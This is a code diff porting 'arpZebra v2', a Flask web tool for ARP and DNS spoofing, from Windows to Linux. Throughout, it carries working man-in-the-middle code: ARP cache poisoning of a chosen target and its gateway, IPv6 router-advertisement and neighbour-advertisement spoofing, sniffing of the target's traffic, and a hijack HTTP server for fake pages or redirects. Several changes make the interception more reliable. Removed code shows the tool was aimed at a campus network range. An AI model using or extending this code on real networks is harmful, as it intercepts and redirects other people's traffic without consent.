@@ -1,16 +1,19 @@
 #!/usr/bin/env python3
 """
-arpZebra v2 - ARP + DNS 欺骗 Web UI
+arpZebra v2 - ARP + DNS 欺骗 Web UI（后端 + API）
 
-用法（管理员 PowerShell）:
+单独运行（需要管理员 / root；日常从 START.bat 或 start.sh 进 v3 界面）:
   python arzebra_v2.py
   浏览器: http://127.0.0.1:5002
+
+Windows 和 Linux 通用：系统相关的查询（网卡、网关、邻居表、提权）都在 plat 模块里。
+S["npf"] 是抓包用的网卡标识：Windows 上是 Npcap 设备名，Linux 上是网卡名
 """
+import errno
 import json
 import os
 import re
 import socket
-import subprocess
 import sys
 import tempfile
 import threading
@@ -19,7 +22,8 @@ import traceback
 
 from flask import Flask, jsonify, request, render_template_string
 from scapy.all import ARP, Ether, IP, UDP, DNS, DNSRR, srp, sendp, sniff
-from scapy.arch.windows import get_windows_if_list
+
+import plat
 
 app = Flask(__name__)
 
@@ -55,61 +59,49 @@ def vendor(mac):
 
 
 def is_admin():
-    try:
-        import ctypes
-        return ctypes.windll.shell32.IsUserAnAdmin() != 0
-    except Exception:
-        return False
+    return plat.is_admin()
 
 
 def list_ifaces():
-    out = []
-    try:
-        for i in get_windows_if_list():
-            g, d = i.get("guid", ""), i.get("description", "")
-            mac, ips = i.get("mac", ""), i.get("ips", [])
-            if not g or not mac:
-                continue
-            if any(x in d for x in ["LightWeight", "QoS Packet", "Filter Driver-0000", "WFP", "Wi-Fi Direct"]):
-                continue
-            v4 = [x for x in ips if ":" not in x and not x.startswith("169.254")]
-            if not v4:
-                continue
-            out.append({"npf": f"\\Device\\NPF_{g}", "desc": d, "mac": mac, "ip": v4[0]})
-    except Exception:
-        pass
-    return out
+    return plat.list_ifaces()
 
 
-_GW_CACHE = {"ip": None, "ts": 0}
+_GW_CACHE = {}       # 网卡 -> [网关, 查询时间]：查到了缓存 60 秒，没查到 10 秒后再试
 
 
-def get_gateway(alias="WLAN"):
-    """只从 WLAN 网卡读取网关，带 60 秒缓存（PowerShell 子进程很慢）"""
+def get_gateway(iface=None):
+    """所选网卡的 IPv4 网关。系统查询要起子进程（Windows 上是 PowerShell，一秒多），所以加缓存"""
+    key = iface or S.get("npf") or ""
     now = time.time()
-    if _GW_CACHE["ip"] and (now - _GW_CACHE["ts"]) < 60:
-        return _GW_CACHE["ip"]
-    try:
-        cmd = ('powershell -NoProfile -Command '
-               '"(Get-NetIPConfiguration -InterfaceAlias \'%s\').IPv4DefaultGateway.NextHop"' % alias)
-        o = subprocess.check_output(cmd, shell=True, timeout=15)
-        for enc in ("utf-8", "gbk", "latin-1"):
-            try:
-                t = o.decode(enc)
-                break
-            except Exception:
-                continue
-        else:
-            t = ""
-        for ln in t.splitlines():
-            ln = ln.strip()
-            if re.match(r"^\d{1,3}(\.\d{1,3}){3}$", ln):
-                _GW_CACHE["ip"] = ln
-                _GW_CACHE["ts"] = now
-                return ln
-    except Exception:
-        pass
-    return None
+    hit = _GW_CACHE.get(key)
+    if hit and now - hit[1] < (60 if hit[0] else 10):
+        return hit[0]
+    gw = plat.default_gateway(key) if key else None
+    _GW_CACHE[key] = [gw, now]
+    return gw
+
+
+# 内核 IP 转发开关的原值：Linux 上它开着时，欺骗期间先关掉（见 plat.forwarding_off）
+_FWD = {"saved": None}
+
+
+def kernel_fwd_on():
+    """开始一次欺骗会话时调用。两个会话（IPv4 / IPv6）共用，只关一次"""
+    if _FWD["saved"] is None and S.get("npf"):
+        try:
+            _FWD["saved"] = plat.forwarding_off(S["npf"])
+        except Exception:
+            _FWD["saved"] = None
+
+
+def kernel_fwd_off():
+    """两个会话都结束了，再把开关改回去"""
+    if _FWD["saved"] and not S["running"] and not _V6.get("running"):
+        try:
+            plat.forwarding_restore(_FWD["saved"])
+        except Exception:
+            pass
+        _FWD["saved"] = None
 
 
 def resolve_mac(npf, ip, tries=2, timeout=2):
@@ -117,19 +109,9 @@ def resolve_mac(npf, ip, tries=2, timeout=2):
     own = (S.get("mymac") or "").lower()
 
     # ---------- 1. 系统 ARP 表 ----------
-    try:
-        cmd = ('powershell -NoProfile -Command '
-               '"(Get-NetNeighbor -IPAddress %s -ErrorAction SilentlyContinue).'
-               'LinkLayerAddress"' % ip)
-        o = subprocess.check_output(cmd, shell=True, timeout=8)
-        txt = o.decode("gbk", errors="replace").strip()
-        m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", txt)
-        if m:
-            mac = m.group(0).replace("-", ":").lower()
-            if mac not in ("00:00:00:00:00:00", "ff:ff:ff:ff:ff:ff", own):
-                return mac
-    except Exception:
-        pass
+    mac = plat.neighbor_mac4(ip, npf)
+    if mac and own and mac != own:
+        return mac
 
     # ---------- 2. scapy 主动探测 ----------
     for _ in range(tries):
@@ -225,7 +207,7 @@ def watch_loop():
 
 
 def pause_watch():
-    """暂停监听线程（释放 Npcap 句柄给 srp 用）"""
+    """暂停监听线程（释放抓包句柄给 srp 用）"""
     if S["watching"]:
         S["_stop_watch"] = True
         time.sleep(1.0)   # watch_loop 的 sniff timeout=0.8，1 秒足够退出
@@ -506,6 +488,7 @@ def start_hijack_server(mode="fake", redirect_to="", port=80):
             return ThreadingHTTPServer.server_bind(self)
 
     last_err = ""
+    in_use = False
     # 端口可能处于 TIME_WAIT，重试 3 次
     for attempt in range(3):
         try:
@@ -515,6 +498,15 @@ def start_hijack_server(mode="fake", redirect_to="", port=80):
             except Exception:
                 srv = ThreadingHTTPServer(("0.0.0.0", int(port)), h)
             srv.daemon_threads = True
+            # Windows 允许「通配地址」和别的监听者并存：绑定成功不等于流量会到这里。
+            # 所以再查一遍，别的进程也在这个端口上通配监听的话，按被占用处理
+            others = sorted({pid for addr, pid in plat.port_owner(port)
+                             if pid != str(os.getpid())
+                             and addr.rsplit(":", 1)[0] in ("0.0.0.0", "[::]")})
+            if others:
+                srv.server_close()
+                last_err = "端口 %d 已被其他进程占用（PID %s）" % (port, ", ".join(others))
+                break
             _HTTPD["server"] = srv
             _HTTPD["mode"] = mode
             _HTTPD["redirect"] = redirect_to
@@ -527,7 +519,10 @@ def start_hijack_server(mode="fake", redirect_to="", port=80):
             return True, ""
         except OSError as e:
             last_err = str(e)[:100]
-            if "10048" in last_err or "Address already in use" in last_err or "仅允许" in last_err:
+            # 端口被占 / 无权限：Linux 是 errno 98、13，Windows 是 10048、10013
+            code = getattr(e, "winerror", None) or e.errno
+            if code in (errno.EADDRINUSE, errno.EACCES, 10048, 10013):
+                in_use = True
                 time.sleep(1.5)
                 continue
             break
@@ -535,6 +530,11 @@ def start_hijack_server(mode="fake", redirect_to="", port=80):
             last_err = str(e)[:100]
             break
 
+    # Linux 上是内核直接拒绝绑定（errno 98）：把占用者查出来，提示和 Windows 一致
+    if in_use:
+        others = sorted({pid for _addr, pid in plat.port_owner(port) if pid != str(os.getpid())})
+        if others:
+            last_err = "端口 %d 已被其他进程占用（PID %s）" % (port, ", ".join(others))
     _HTTPD["error"] = last_err
     return False, last_err
 
@@ -668,85 +668,39 @@ def _v6_known(addr):
     return _v6_key(tgt_ll) == k or any(_v6_key(a) == k for a in known)
 
 
-def _v6_ps(cmd, timeout=12):
-    """执行 PowerShell（列表参数形式，不经 shell 拼接）"""
-    try:
-        o = subprocess.check_output(["powershell", "-NoProfile", "-Command", cmd],
-                                    timeout=timeout,
-                                    stderr=subprocess.DEVNULL)
-        for enc in ("utf-8", "gbk", "latin-1"):
-            try:
-                return o.decode(enc).strip()
-            except Exception:
-                continue
-    except Exception:
-        pass
-    return ""
-
-
 def _v6_get_ll():
-    """获取本机链路本地 IPv6"""
-    out = _v6_ps("(Get-NetIPAddress -AddressFamily IPv6 -InterfaceAlias 'WLAN' "
-                 "-ErrorAction SilentlyContinue | Where-Object { $_.IPAddress -like 'fe80*' } | "
-                 "Select-Object -First 1).IPAddress")
-    for line in out.splitlines():
-        line = line.strip()
-        if line.lower().startswith("fe80"):
-            return line.split("%")[0]
-    return None
+    """本机链路本地 IPv6"""
+    ll, _guas = plat.my_ipv6(S.get("npf"))
+    return ll
 
 
 def _v6_get_gw():
     """获取 IPv6 网关 LL 和 MAC（三层 fallback）"""
-    gw_ll = None
+    iface = S.get("npf")
+    gw_ll = plat.default_gateway6(iface)
     gw_mac = None
 
-    # 1. 网关 LL
-    out = _v6_ps("(Get-NetRoute -DestinationPrefix '::/0' -ErrorAction SilentlyContinue | "
-                 "Sort-Object RouteMetric | Select-Object -First 1).NextHop")
-    for line in out.splitlines():
-        line = line.strip()
-        if ":" in line and line.lower().startswith("fe80"):
-            gw_ll = line.split("%")[0]
-            break
-        if ":" in line:
-            gw_ll = line.split("%")[0]
-            break
-
-    # 2. 网关 MAC：先查 NDP 表
+    # 1. 网关 MAC：先查系统邻居表
+    nb6 = plat.neighbors6(iface)
     if gw_ll:
-        out = _v6_ps("(Get-NetNeighbor -AddressFamily IPv6 -IPAddress '%s' "
-                     "-ErrorAction SilentlyContinue).LinkLayerAddress" % gw_ll)
-        m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", out)
-        if m:
-            mac = m.group(0).replace("-", ":").lower()
-            if mac not in ("00:00:00:00:00:00", "ff:ff:ff:ff:ff:ff"):
-                gw_mac = mac
+        for a, m in nb6:
+            if _v6_key(a) == _v6_key(gw_ll):
+                gw_mac = m
+                break
 
-    # 3. fallback：从 IPv4 ARP 表查网关 MAC（网关 IPv4 = S["gateway"]）
+    # 2. fallback：IPv4 网关和 IPv6 网关通常是同一台设备，借 IPv4 的 ARP 表
     if not gw_mac and S.get("gateway"):
-        out = _v6_ps("(Get-NetNeighbor -AddressFamily IPv4 -IPAddress '%s' "
-                     "-ErrorAction SilentlyContinue).LinkLayerAddress" % S["gateway"])
-        m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", out)
-        if m:
-            mac = m.group(0).replace("-", ":").lower()
-            if mac not in ("00:00:00:00:00:00", "ff:ff:ff:ff:ff:ff"):
-                gw_mac = mac
+        gw_mac = plat.neighbor_mac4(S["gateway"], iface)
 
-    # 4. 再 fallback：扫 NDP 表找 fe80 邻居
+    # 3. 再 fallback：邻居表里任一 fe80 邻居（不是本机）
     if not gw_mac:
-        out = _v6_ps("Get-NetNeighbor -AddressFamily IPv6 -ErrorAction SilentlyContinue | "
-                     "Where-Object { $_.IPAddress -like 'fe80*' -and "
-                     "$_.LinkLayerAddress -ne '00-00-00-00-00-00' } | "
-                     "ForEach-Object { $_.LinkLayerAddress }")
-        m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", out)
-        if m:
-            mac = m.group(0).replace("-", ":").lower()
-            if mac not in ("00:00:00:00:00:00", "ff:ff:ff:ff:ff:ff") \
-                    and mac != (S.get("mymac") or "").lower():
-                gw_mac = mac
+        own = (S.get("mymac") or "").lower()
+        for a, m in nb6:
+            if a.lower().startswith("fe80") and m != own:
+                gw_mac = m
+                break
 
-    return gw_ll, gw_mac
+    return (gw_ll.split("%")[0] if gw_ll else None), gw_mac
 
 
 def _v6_ra_loop():
@@ -802,22 +756,13 @@ def _v6_na_gw_loop():
 
 
 def _v6_lookup_target_addrs(tmac):
-    """从系统 NDP 表查目标 MAC 对应的 IPv6 地址：返回 (链路本地, [全局地址])"""
+    """从系统邻居表查目标 MAC 对应的 IPv6 地址：返回 (链路本地, [全局地址])"""
     tm = (tmac or "").lower()
     if not tm:
         return None, []
-    out = _v6_ps("Get-NetNeighbor -AddressFamily IPv6 -ErrorAction SilentlyContinue | "
-                 "Where-Object { $_.LinkLayerAddress } | "
-                 "ForEach-Object { \"$($_.IPAddress)|$($_.LinkLayerAddress)\" }")
     ll, guas = None, []
-    for line in out.splitlines():
-        if "|" not in line:
-            continue
-        a, m = line.split("|", 1)
-        if m.strip().replace("-", ":").lower() != tm:
-            continue
-        a = a.strip().split("%")[0]
-        if not a or a.lower().startswith("ff"):
+    for a, m in plat.neighbors6(S.get("npf")):
+        if m != tm or a.lower().startswith("ff"):
             continue
         if a.lower().startswith("fe80"):
             ll = ll or a
@@ -828,17 +773,16 @@ def _v6_lookup_target_addrs(tmac):
 
 def _v6_get_my_gua():
     """本机全局 IPv6（AAAA 应答用；没有则对 AAAA 回 NODATA 让目标回落 IPv4）"""
-    out = _v6_ps("Get-NetIPAddress -AddressFamily IPv6 -ErrorAction SilentlyContinue | "
-                 "Where-Object { $_.IPAddress -match '^(2|3)' } | "
-                 "Select-Object -First 1 -ExpandProperty IPAddress")
-    for line in out.splitlines():
-        line = line.strip()
-        if ":" in line and not line.lower().startswith(("fe80", "ff")):
-            return line.split("%")[0]
-    return None
+    _ll, guas = plat.my_ipv6(S.get("npf"))
+    return guas[0] if guas else None
 
 
-_v6_arp_cache = {"t": 0, "mac": None}
+_v6_arp_cache = {"t": 0, "mac": None, "miss": 0}
+
+
+def _same_net(a, b):
+    """同一个 /24（界面里的扫描也是按 /24 算的）"""
+    return a.rsplit(".", 1)[0] == b.rsplit(".", 1)[0]
 
 
 def _v6_dst_mac():
@@ -853,44 +797,39 @@ def _v6_dst_mac():
             and mac != (S.get("gw_mac") or "").lower() \
             and mac != (_V6.get("gw_mac") or "").lower()
 
+    def _hit(mac):
+        _v6_arp_cache["mac"] = mac
+        _v6_arp_cache["t"] = now
+        return mac
+
     # 0. v6 启动时指定的目标 → 直接用（但要是本机/网关的 MAC 就不能用）
     tm = (_V6.get("target_mac") or "").lower()
     if _ok(tm):
-        _v6_arp_cache["mac"] = tm
-        _v6_arp_cache["t"] = now
-        return tm
+        return _hit(tm)
 
-    # 10 秒缓存：下面两步都要起 PowerShell，不能每个下行包都查一遍
+    # 10 秒缓存：下面两步都要查系统表，不能每个下行包都查一遍
     cached = (_v6_arp_cache["mac"] or "").lower()
     if _ok(cached) and now - _v6_arp_cache["t"] < 10:
         return cached
+    # 刚查过且没有 → 2 秒内不再查（下行的每个包都会走到这里）
+    if now - _v6_arp_cache["miss"] < 2:
+        return None
+    _v6_arp_cache["miss"] = now
 
     # 1. 精确查目标 IPv4
     tgt = S.get("target")
     if tgt:
-        out = _v6_ps("(Get-NetNeighbor -AddressFamily IPv4 -IPAddress '%s' "
-                     "-ErrorAction SilentlyContinue).LinkLayerAddress" % tgt)
-        m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", out)
-        if m:
-            mac = m.group(0).replace("-", ":").lower()
-            if _ok(mac):
-                _v6_arp_cache["mac"] = mac
-                _v6_arp_cache["t"] = now
-                return mac
+        mac = plat.neighbor_mac4(tgt, S.get("npf"))
+        if _ok(mac):
+            return _hit(mac)
 
-    # 2. 退化：扫所有 172.20.* 但排除本机和网关
-    out = _v6_ps("Get-NetNeighbor -AddressFamily IPv4 -ErrorAction SilentlyContinue | "
-                 "Where-Object { $_.LinkLayerAddress -ne '00-00-00-00-00-00' -and "
-                 "$_.IPAddress -like '172.20.*' -and $_.State -ne 'Unreachable' } | "
-                 "ForEach-Object { $_.LinkLayerAddress }")
-    for line in out.splitlines():
-        m = re.search(r"(?:[0-9A-Fa-f]{2}[-:]){5}[0-9A-Fa-f]{2}", line)
-        if m:
-            mac = m.group(0).replace("-", ":").lower()
-            if _ok(mac):
-                _v6_arp_cache["mac"] = mac
-                _v6_arp_cache["t"] = now
-                return mac
+    # 2. 退化：与本机同网段的邻居，排除本机和网关
+    my, gw = S.get("myip") or "", S.get("gateway") or ""
+    for ip, mac in plat.neighbors4(S.get("npf")):
+        if ip in (my, gw) or not _same_net(ip, my):
+            continue
+        if _ok(mac):
+            return _hit(mac)
     return None
 
 
@@ -1028,7 +967,7 @@ def _v6_start(target=None):
         return False, "本机无链路本地 IPv6 地址"
     gw_ll, gw_mac = _v6_get_gw()
 
-    # 停监听释放 Npcap 句柄（v6 sniff 要接管，与 /api/start 相同）
+    # 停监听释放抓包句柄（v6 sniff 要接管，与 /api/start 相同）
     if S["watching"]:
         S["_stop_watch"] = True
         S["watching"] = False
@@ -1065,6 +1004,7 @@ def _v6_start(target=None):
             "err": "", "start_ts": time.time(),
         })
 
+    kernel_fwd_on()      # 内核转发开着时会和用户态转发重复发包
     threading.Thread(target=_v6_ra_loop, daemon=True).start()
     threading.Thread(target=_v6_na_gw_loop, daemon=True).start()
     threading.Thread(target=_v6_sniff_loop, daemon=True).start()
@@ -1128,6 +1068,7 @@ def api_v6_start():
 def api_v6_stop():
     try:
         _v6_stop()
+        kernel_fwd_off()
         return ok()
     except Exception as e:
         return err("v6 stop: " + str(e), 500)
@@ -1354,17 +1295,27 @@ def sniff_loop():
         except Exception:
             pass
 
-    try:
-        sniff(iface=S["npf"], prn=handle, store=False,
-              filter=f"host {S['target']}", timeout=7200)
-    except Exception as e:
-        with LK:
-            S["err"] = f"sniff: {str(e)[:60]}"
+    # 分段嗅探：原来是一次性等 7200 秒，到点后线程静默退出，而 ARP 投毒还在继续，
+    # 目标的流量到了本机却没人转发（运行两小时后目标断网）。偶发异常也不该让线程永久死掉
+    while S["running"]:
+        try:
+            sniff(iface=S["npf"], prn=handle, store=False,
+                  filter=f"host {S['target']}", timeout=60)
+        except Exception as e:
+            with LK:
+                S["err"] = f"sniff: {str(e)[:60]}"
+            if not S["running"]:
+                break
+            time.sleep(1)
 
 
 def restore_arp(fast=False):
     """把目标和网关的 ARP 表改回真实 MAC。
-    fast=True：控制台被直接关闭时用（系统只给约 5 秒），去掉全部等待"""
+    fast=True：控制台被直接关闭时用（系统只给约 5 秒），去掉多余的等待
+
+    两条路径都要持续发 1 秒以上。Linux 内核对 ARP 应答有 1 秒的 locktime（arp_tbl 的 LOCKTIME）：
+    距上一次更新不到 1 秒、MAC 又不同的应答会被直接忽略。欺骗是 1.5 秒一轮，最后一轮可能刚发出去，
+    只在一瞬间连发几轮恢复会被整个忽略——之后没人再发，目标会一直断网，直到它自己重新解析"""
     if not S["target_mac"] or not S["gw_mac"]:
         return
     try:
@@ -1374,10 +1325,11 @@ def restore_arp(fast=False):
         p2 = Ether(dst=S["gw_mac"]) / ARP(
             op=2, psrc=S["target"], hwsrc=S["target_mac"],
             pdst=S["gateway"], hwdst=S["gw_mac"])
-        for _ in range(3 if fast else 5):
+        rounds, gap = (4, 0.5) if fast else (6, 0.25)
+        for i in range(rounds):
             sendp([p1, p2], iface=S["npf"], verbose=0)
-            if not fast:
-                time.sleep(0.2)
+            if i < rounds - 1:
+                time.sleep(gap)
     except Exception:
         pass
 
@@ -1495,7 +1447,8 @@ def api_probe():
         if not mac:
             return err(f"{ip} 无 ARP 响应（离线或不同广播域）", 404)
         gw = (S["gw_mac"] or "").lower()
-        is_gw = bool(gw and mac.lower() == gw)
+        # 网关的 MAC 不一定解析过（gw_mac 要到开始欺骗时才填），所以 IP 相等也算
+        is_gw = bool(ip == S.get("gateway") or (gw and mac.lower() == gw))
         if not is_gw:
             add_device(ip, mac, "probe")
         return ok(ip=ip, mac=mac, vendor=vendor(mac), is_gateway=is_gw)
@@ -1611,7 +1564,7 @@ def api_start():
         if t.endswith(".255") or t.endswith(".0"):
             return err("广播/网络地址")
 
-        # 先停监听（释放 Npcap 句柄给 srp）
+        # 先停监听（释放抓包句柄给 srp）
         if S["watching"]:
             S["_stop_watch"] = True
             S["watching"] = False
@@ -1640,6 +1593,7 @@ def api_start():
         S["err"] = ""
         S["running"] = True
 
+        kernel_fwd_on()      # 内核转发开着时会和用户态转发重复发包
         threading.Thread(target=spoof_loop, daemon=True).start()
         threading.Thread(target=sniff_loop, daemon=True).start()
         return ok(target=t, target_mac=tmac, gateway_mac=gwmac)
@@ -1653,6 +1607,7 @@ def api_stop():
         S["running"] = False
         time.sleep(0.2)
         restore_arp()
+        kernel_fwd_off()
         return ok()
     except Exception as e:
         return err(f"stop: {e}", 500)
@@ -1865,8 +1820,8 @@ async function loadIfaces(){
     s.appendChild(o);
   });
   if(ifaces.length){
-    // 自动优先选校园网 / WLAN 网卡
-    let idx = ifaces.findIndex(x=>x.ip && x.ip.startsWith('172.20.'));
+    // 自动优先选默认路由那张网卡，其次是无线网卡
+    let idx = ifaces.findIndex(x=>x.default);
     if(idx<0) idx = ifaces.findIndex(x=>/Realtek|WiFi|Wireless/i.test(x.desc));
     if(idx<0) idx = 0;
     s.value = idx;
@@ -2050,7 +2005,7 @@ setInterval(poll,1000);
 
 if __name__ == "__main__":
     if not is_admin():
-        print("[!] 需要管理员权限：右键 PowerShell → 以管理员身份运行")
+        print("[!] 需要管理员 / root 权限：%s" % plat.admin_hint())
         input("按回车退出...")
         sys.exit(1)
     print("=" * 56)
